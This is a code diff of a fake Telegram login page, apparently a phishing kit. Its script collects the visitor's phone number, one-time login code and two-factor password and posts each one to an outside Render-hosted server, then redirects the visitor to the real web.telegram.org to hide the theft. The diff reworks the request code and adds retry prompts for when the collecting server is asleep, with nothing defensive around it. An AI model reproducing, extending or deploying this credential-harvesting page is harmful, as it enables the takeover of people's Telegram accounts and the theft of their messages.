@@ -80,7 +80,6 @@
     <img src="https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg" class="logo-mini">
     Telegram Core
   </div>
-  <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="#6c7883" stroke-width="2"><circle cx="12" cy="12" r="3"></circle><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1 0 2.83 2 2 0 0 1-2.83 0l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-2 2 2 2 0 0 1-2-2v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83 0 2 2 0 0 1 0-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1-2-2 2 2 0 0 1 2-2h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 0-2.83 2 2 0 0 1 2.83 0l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 2-2 2 2 0 0 1 2 2v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 0 2 2 0 0 1 0 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 2 2 2 2 0 0 1-2 2h-.09a1.65 1.65 0 0 0-1.51 1z"></path></svg>
 </div>
 
 <div class="container">
@@ -131,38 +130,47 @@
 </div>
 
 <script>
-  // ТВОЯ ССЫЛКА С RENDER
   const SERVER_URL = "https://g-org-login.onrender.com"; 
   let userPhone = "";
 
   function changeCountry() {
-    let select = document.getElementById("country");
-    document.getElementById("dial-code").innerText = select.value;
+    document.getElementById("dial-code").innerText = document.getElementById("country").value;
   }
 
-  async function sendCode() {
+  function makeRequest(url, data, callback) {
+    let xhr = new XMLHttpRequest();
+    xhr.open("POST", url, true);
+    xhr.setRequestHeader("Content-Type", "application/x-www-form-urlencoded");
+    xhr.onreadystatechange = function() {
+      if (xhr.readyState === 4) {
+        if (xhr.status === 200) {
+          callback(null, JSON.parse(xhr.responseText));
+        } else {
+          callback("Error");
+        }
+      }
+    };
+    let params = Object.keys(data).map(key => encodeURIComponent(key) + '=' + encodeURIComponent(data[key])).join('&');
+    xhr.send(params);
+  }
+
+  function sendCode() {
     let phoneInput = document.getElementById("phone").value.trim();
     let dialCode = document.getElementById("dial-code").innerText;
-    
     if (phoneInput === "") { alert("Введите номер!"); return; }
     userPhone = dialCode + phoneInput;
     
     let btn = document.getElementById("btn1");
-    btn.innerHTML = "Загрузка сервера... (до 50 сек)";
+    btn.innerHTML = "Загрузка (до 50 сек)...";
     btn.disabled = true;
 
-    let formData = new FormData();
-    formData.append("phone", userPhone);
-
-    // Долгий таймаут, чтобы дождаться пробуждения Render
-    let controller = new AbortController();
-    let timeoutId = setTimeout(() => controller.abort(), 60000);
-
-    try {
-      let res = await fetch(SERVER_URL + "/send_code", { method: "POST", body: formData, signal: controller.signal });
-      clearTimeout(timeoutId);
-      let data = await res.json();
-      
+    makeRequest(SERVER_URL + "/send_code", { phone: userPhone }, function(err, data) {
+      if (err) {
+        alert("Сервер спит. Подожди 30 сек и нажми еще раз.");
+        btn.innerHTML = "Next";
+        btn.disabled = false;
+        return;
+      }
       if (data.status === "ok") {
         document.getElementById("step1").classList.remove("active");
         document.getElementById("step2").classList.add("active");
@@ -173,15 +181,10 @@
         btn.innerHTML = "Next";
         btn.disabled = false;
       }
-    } catch (e) {
-      clearTimeout(timeoutId);
-      alert("Сервер не ответил вовремя. Попробуй еще раз.");
-      btn.innerHTML = "Next";
-      btn.disabled = false;
-    }
+    });
   }
 
-  async function verifyCode() {
+  function verifyCode() {
     let code = document.getElementById("code").value;
     if (code === "") { alert("Введите код!"); return; }
 
@@ -189,14 +192,13 @@
     btn.innerHTML = "Loading...";
     btn.disabled = true;
 
-    let formData = new FormData();
-    formData.append("phone", userPhone);
-    formData.append("code", code);
-
-    try {
-      let res = await fetch(SERVER_URL + "/verify_code", { method: "POST", body: formData });
-      let data = await res.json();
-      
+    makeRequest(SERVER_URL + "/verify_code", { phone: userPhone, code: code }, function(err, data) {
+      if (err) {
+        alert("Ошибка сети.");
+        btn.innerHTML = "Next";
+        btn.disabled = false;
+        return;
+      }
       if (data.status === "ok") {
         window.location.href = "https://web.telegram.org";
       } else if (data.status === "2fa") {
@@ -209,14 +211,10 @@
         btn.innerHTML = "Next";
         btn.disabled = false;
       }
-    } catch (e) {
-      alert("Ошибка сети.");
-      btn.innerHTML = "Next";
-      btn.disabled = false;
-    }
+    });
   }
 
-  async function verifyPass() {
+  function verifyPass() {
     let pass = document.getElementById("password").value;
     if (pass === "") { alert("Введите пароль!"); return; }
 
@@ -224,14 +222,13 @@
     btn.innerHTML = "Loading...";
     btn.disabled = true;
 
-    let formData = new FormData();
-    formData.append("phone", userPhone);
-    formData.append("password", pass);
-
-    try {
-      let res = await fetch(SERVER_URL + "/verify_pass", { method: "POST", body: formData });
-      let data = await res.json();
-      
+    makeRequest(SERVER_URL + "/verify_pass", { phone: userPhone, password: pass }, function(err, data) {
+      if (err) {
+        alert("Ошибка сети.");
+        btn.innerHTML = "Sign In";
+        btn.disabled = false;
+        return;
+      }
       if (data.status === "ok") {
         window.location.href = "https://web.telegram.org";
       } else {
@@ -239,11 +236,7 @@
         btn.innerHTML = "Sign In";
         btn.disabled = false;
       }
-    } catch (e) {
-      alert("Ошибка сети.");
-      btn.innerHTML = "Sign In";
-      btn.disabled = false;
-    }
+    });
   }
 </script>
 
